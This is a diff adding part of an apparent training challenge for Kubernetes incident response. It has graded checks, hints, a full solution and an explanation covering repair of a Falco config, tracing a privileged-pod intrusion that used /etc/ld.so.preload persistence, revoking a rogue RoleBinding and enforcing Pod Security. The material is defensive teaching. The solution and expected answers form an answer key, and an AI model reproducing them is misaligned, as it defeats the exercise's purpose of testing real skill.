+          "container.image.repository": "nginx",
+          "container.image.tag": "1.27",
+          "k8s.ns.name": "prod",
+          "k8s.pod.name": "web-5c9d7",
+          "evt.time": "02:00:00.551203918",
+          "evt.datetime": "2026-01-15T02:00:00.551203918Z",
+          "evt.type": "execve",
+          "evt.dir": "<",
+          "proc.name": "sh",
+          "proc.exepath": "/bin/sh",
+          "proc.cmdline": "sh -c nginx -s reload",
+          "proc.pname": "runc",
+          "proc.tty": 0
+        }
+      ]
+    },
+    "objectives": [
+      {
+        "id": "o1",
+        "text": "Falco runs with its settings intact",
+        "checks": [
+          {
+            "type": "commandOutput",
+            "command": "systemctl is-active falco",
+            "matches": "^active$"
+          },
+          {
+            "type": "yamlPath",
+            "path": "/etc/falco/falco.yaml",
+            "query": "file_output.filename",
+            "equals": "/var/log/falco/events.log"
+          },
+          {
+            "type": "yamlPath",
+            "path": "/etc/falco/falco.yaml",
+            "query": "rules_files[2]",
+            "equals": "/etc/falco/rules.d"
+          }
+        ]
+      },
+      {
+        "id": "o2",
+        "text": "The intrusion is reconstructed",
+        "checks": [
+          {
+            "type": "commandOutput",
+            "command": "cat /root/ir/pod.txt",
+            "matches": "^\\s*prod/pay-debug\\s*$"
+          },
+          {
+            "type": "commandOutput",
+            "command": "cat /root/ir/file.txt",
+            "matches": "^\\s*/etc/ld\\.so\\.preload\\s*$"
+          },
+          {
+            "type": "commandOutput",
+            "command": "cat /root/ir/user.txt",
+            "matches": "^\\s*kai\\s*$"
+          }
+        ]
+      },
+      {
+        "id": "o3",
+        "text": "The intruder's foothold and access are removed",
+        "checks": [
+          {
+            "type": "resourceExists",
+            "kind": "Pod",
+            "name": "pay-debug",
+            "namespace": "prod",
+            "negate": true
+          },
+          {
+            "type": "resourceExists",
+            "kind": "RoleBinding",
+            "name": "kai-admin",
+            "namespace": "prod",
+            "negate": true
+          },
+          {
+            "type": "rbacCan",
+            "as": "kai",
+            "verb": "create",
+            "resource": "pods",
+            "expect": false,
+            "namespace": "prod"
+          },
+          {
+            "type": "rbacCan",
+            "as": "zoe",
+            "verb": "create",
+            "resource": "pods",
+            "expect": true,
+            "namespace": "prod"
+          },
+          {
+            "type": "resourceField",
+            "kind": "Pod",
+            "name": "web-5c9d7",
+            "query": "status.phase",
+            "namespace": "prod",
+            "equals": "Running"
+          }
+        ]
+      },
+      {
+        "id": "o4",
+        "text": "prod rejects privileged pods",
+        "checks": [
+          {
+            "type": "resourceField",
+            "kind": "Namespace",
+            "name": "prod",
+            "query": "metadata.labels['pod-security.kubernetes.io/enforce']",
+            "equals": "baseline"
+          },
+          {
+            "type": "commandOutput",
+            "command": "kubectl run t -n prod --image=busybox:1.36 --overrides='{\"spec\":{\"containers\":[{\"name\":\"t\",\"image\":\"busybox:1.36\",\"securityContext\":{\"privileged\":true}}]}}'",
+            "contains": "violates PodSecurity"
+          }
+        ]
+      }
+    ],
+    "hints": [
+      {
+        "text": "`systemctl status falco` shows the YAML error and its line. YAML does not allow tabs for indentation.",
+        "cost": 10
+      },
+      {
+        "text": "`journalctl -u falco | grep 'below /etc'` after the restart.",
+        "cost": 5
+      },
+      {
+        "text": "`jq -c 'select(.objectRef.name == \"pay-debug\") | [.verb, .objectRef.subresource, .user.username, .responseStatus.code]' audit.log`",
+        "cost": 5
+      },
+      {
+        "text": "`kubectl get rolebindings -n prod -o wide` shows each binding's subjects.",
+        "cost": 5
+      }
+    ],
+    "solution": [
+      "systemctl status falco",
+      "sed -i 's/^\\t/  /' /etc/falco/falco.yaml",
+      "systemctl restart falco",
+      "journalctl -u falco --no-pager | grep -E 'below /etc|shell was spawned'",
+      "echo prod/pay-debug > /root/ir/pod.txt",
+      "echo /etc/ld.so.preload > /root/ir/file.txt",
+      "jq -c 'select(.objectRef.name == \"pay-debug\") | [.verb, .objectRef.subresource, .user.username, .responseStatus.code]' /var/log/kubernetes/audit/audit.log",
+      "echo kai > /root/ir/user.txt",
+      "kubectl delete pod pay-debug -n prod",
+      "kubectl get rolebindings -n prod -o wide",
+      "kubectl delete rolebinding kai-admin -n prod",
+      "kubectl label ns prod pod-security.kubernetes.io/enforce=baseline"
+    ],
+    "explanation": "Runtime security is a loop: **detect** (Falco must actually be running: monitor the service itself), **attribute** (the audit log ties actions to identities), **contain** (remove the foothold and the access), and **prevent** (admission control so the same pod cannot be created again).\n\n`/etc/ld.so.preload` is a classic persistence and hooking technique: every dynamically linked program loads the listed library. It only worked here because the pod was privileged and its root filesystem writable, which is exactly what baseline Pod Security and immutable containers rule out.",
+    "references": [
+      "https://falco.org/docs/concepts/outputs/",
+      "https://kubernetes.io/docs/tasks/debug/debug-cluster/audit/",
+      "https://kubernetes.io/docs/concepts/security/pod-security-admission/"
+    ]
+  }
+]
